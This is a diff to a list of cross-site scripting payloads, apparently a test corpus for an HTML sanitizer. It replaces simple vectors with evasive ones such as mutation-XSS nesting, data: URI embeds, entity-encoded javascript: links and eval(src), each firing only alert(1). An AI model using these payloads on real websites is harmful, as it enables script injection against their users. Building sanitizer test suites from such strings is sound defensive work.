@@ -1,19 +1,27 @@
-<img src=x onerror=alert(document.domain)>
+<form id="test"></form><button form="test" formaction="javascript:alert(1)">X</button>
 
-<svg onload=alert(1)>
+<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror=alert(1)>">
 
-<details open ontoggle=alert(1)><summary>test</summary>xss</details>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
 
-[link](javascript:alert(1))
+<object data="data:text/html,<script>alert(1)</script>">
 
-<a href="javascript:alert(1)">click</a>
+<embed src="data:text/html,<script>alert(1)</script>">
 
-<iframe src="javascript:alert(1)"></iframe>
+<div style="background-image:url(javascript:alert(1))">
 
-<input onfocus=alert(1) autofocus>
+<link rel=import href="data:text/html,<script>alert(1)</script>">
 
-<video><source onerror="alert(1)">
+<a href="&#x6a;avascript:alert(1)">click</a>
 
-<body onload=alert(1)>
+<a href="javascript:alert(1)">click2</a>
 
-<marquee onstart=alert(1)>
+<a href="jav&#x09;ascript:alert(1)">click3</a>
+
+<img src="x" onerror/="alert(1)">
+
+<img src=x:alert(alt) onerror=eval(src) alt=1>
+
+<style>@import'data:text/css,*{x:expression(alert(1))}';</style>
+
+<isindex type=image src=1 onerror=alert(1)>
